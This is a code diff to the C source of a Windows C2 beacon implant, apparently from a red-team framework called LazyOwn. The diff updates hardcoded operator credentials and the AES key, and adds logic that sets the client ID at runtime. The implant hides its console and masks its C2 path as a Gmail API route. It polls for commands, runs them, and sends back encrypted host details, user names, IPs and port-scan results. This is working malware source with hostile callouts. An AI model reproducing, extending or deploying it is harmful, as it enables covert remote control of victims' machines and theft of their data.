@@ -11,6 +11,7 @@
 #include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
+#include <ctype.h>
 #include <io.h>
 #include <process.h>
 #include <time.h>
@@ -242,19 +243,60 @@ unsigned char OBF_USER_AGENT[] = { 126,92,73,90,95,95,82,28,6,29,3,19,27,100,90,
 #define MAX_RESPONSE_SIZE 2097152
 #define C2_URL "https://192.168.122.1:4444"
 #define MALEABLE "/gmail/v1/users/"
-#define CLIENT_ID "windows"
+#define CLIENT_ID "lazyown_auto"
+#define LCLIENT_ID L"lazyown_auto"
 #define SLEEP_BASE 6000  // ms
 #define MIN_JITTER 30    // 30%
 #define MAX_JITTER 60    // 60%
 #define MAX_RETRIES 3
 #define C2_HOST "192.168.122.1"
 #define LC2_HOST L"192.168.122.1"
-#define C2_USER "operator_kvo9l4m6"
-#define C2_PASS "FW7sJTe*#Zd#)Chvydmx"
+#define C2_USER "operator_y57e6wnr"
+#define C2_PASS "bkuq(+WCl#A^M+jY=fv)"
 #define C2_PORT 4444
 #define CONFIG_PATH L"/config.json"
-#define C2_PATH "/gmail/v1/users/windows"
-#define LC2_PATH L"/gmail/v1/users/windows"
+#define C2_PATH "/gmail/v1/users/lazyown_auto"
+#define LC2_PATH L"/gmail/v1/users/lazyown_auto"
+static char g_client_id[64] = CLIENT_ID;
+static char g_c2_path[128] = "/gmail/v1/users/" CLIENT_ID;
+static WCHAR g_lc2_path[128] = L"/gmail/v1/users/" LCLIENT_ID;
+
+static BOOL valid_runtime_client_id(const char* value) {
+    size_t length = value ? strlen(value) : 0;
+    if (length == 0 || length >= sizeof(g_client_id)) return FALSE;
+    if (!isalnum((unsigned char)value[0])) return FALSE;
+    for (size_t index = 0; index < length; index++) {
+        char ch = value[index];
+        if (!isalnum((unsigned char)ch) && ch != '_' && ch != '-') return FALSE;
+    }
+    return TRUE;
+}
+
+static void init_client_id(void) {
+    char candidate[64] = {0};
+    DWORD env_len = GetEnvironmentVariableA("LZ_CLIENT_ID", candidate, sizeof(candidate));
+    if (env_len == 0 || env_len >= sizeof(candidate)) {
+        candidate[0] = '\0';
+        char path[MAX_PATH] = {0};
+        if (GetModuleFileNameA(NULL, path, sizeof(path))) {
+            char* base = strrchr(path, '\\');
+            base = base ? base + 1 : path;
+            char* dot = strrchr(base, '.');
+            if (dot) *dot = '\0';
+            const char* suffix = strstr(base, "beacon_");
+            if (suffix) {
+                strncpy(candidate, suffix, sizeof(candidate) - 1);
+                candidate[sizeof(candidate) - 1] = '\0';
+            }
+        }
+    }
+    if (valid_runtime_client_id(candidate)) {
+        strncpy(g_client_id, candidate, sizeof(g_client_id) - 1);
+        g_client_id[sizeof(g_client_id) - 1] = '\0';
+    }
+    snprintf(g_c2_path, sizeof(g_c2_path), "%s%s", MALEABLE, g_client_id);
+    MultiByteToWideChar(CP_ACP, 0, g_c2_path, -1, g_lc2_path, (int)(sizeof(g_lc2_path) / sizeof(WCHAR)));
+}
 #ifndef min
 #define min(a,b) (((a) < (b)) ? (a) : (b))
 #endif
@@ -384,7 +426,7 @@ typedef NTSTATUS (NTAPI *PSECPKG_KERNEL_FUNCTION)(
 
 
 // Clave AES-256 en bytes
-const char* aes_key_hex = "e284e1b8ae3b71d5dde0dcb28d7b83d199c0f3dd0058dba2a43c60bb25a157a7";
+const char* aes_key_hex = "d351db9faefb1b88e886eb51b380a0e82773d218f0a44bb262a1a9a1e0531617";
 
 BYTE aes_key[32];
 
@@ -4715,7 +4757,7 @@ char* GetC2Command(const char* host, const char* path) {
     HINTERNET hRequest = WinHttpOpenRequest(
         hConnect,
         L"GET",
-        LC2_PATH,
+        g_lc2_path,
         NULL,
         WINHTTP_NO_REFERER,
         WINHTTP_DEFAULT_ACCEPT_TYPES,
@@ -5779,14 +5821,14 @@ send_response:
         goto send_response;
     }
 
-    cJSON_AddStringToObject(json_obj, "id", "windows" && strlen("windows") > 0 ? "windows" : "windows");
+    cJSON_AddStringToObject(json_obj, "id", g_client_id);
     cJSON_AddStringToObject(json_obj, "output", output && strlen(output) > 0 ? output : "Command executed with no output");
     cJSON_AddStringToObject(json_obj, "error", error ? error : "");
     cJSON_AddStringToObject(json_obj, "hostname", hostname ? hostname : "unknown");
     cJSON_AddStringToObject(json_obj, "ips", ips ? ips : "unknown");
     cJSON_AddStringToObject(json_obj, "user", user ? user : "unknown");
     cJSON_AddNumberToObject(json_obj, "pid", (double)GetCurrentProcessId());
-    cJSON_AddStringToObject(json_obj, "client", "windows");
+    cJSON_AddStringToObject(json_obj, "client", g_client_id);
     cJSON_AddStringToObject(json_obj, "command", command ? command : "unknown");
     cJSON_AddStringToObject(json_obj, "discovered_ips", discoveredLiveHosts ? discoveredLiveHosts : "");
     cJSON_AddStringToObject(json_obj, "result_portscan", portScanResults ? portScanResults : "");
@@ -5818,7 +5860,7 @@ send_response:
 
     
     char url[512];
-    snprintf(url, sizeof(url), "%s%s%s", C2_URL, MALEABLE, CLIENT_ID);
+    snprintf(url, sizeof(url), "%s%s%s", C2_URL, MALEABLE, g_client_id);
 
     char *encrypted = encrypt_data(json_str);
     if (encrypted) {
@@ -5847,6 +5889,9 @@ int main() {
     xor_string((char*)OBF_USER_AGENT, sizeof(OBF_USER_AGENT)-1, XOR_KEY);
     ShowWindow(GetConsoleWindow(), SW_HIDE);
     hex_to_bytes(aes_key_hex, aes_key, 32);
+    init_client_id();
+    printf("[D] runtime client id: %s (path: %s)\n", g_client_id, g_c2_path);
+    fflush(stdout);
     // Load configuration
     if (!load_lazyconf()) {
         printf("[-] Using fallback config (failed to reach C2 at %ls:%d)\n", LC2_HOST, C2_PORT);
@@ -5891,7 +5936,7 @@ int main() {
 
     // Bucle principal
     while (1) {
-        char* command = GetC2Command(C2_HOST, C2_PATH);
+        char* command = GetC2Command(C2_HOST, g_c2_path);
         if (command && strlen(command) > 0) {
             handleAdversary(command);
             free(command);
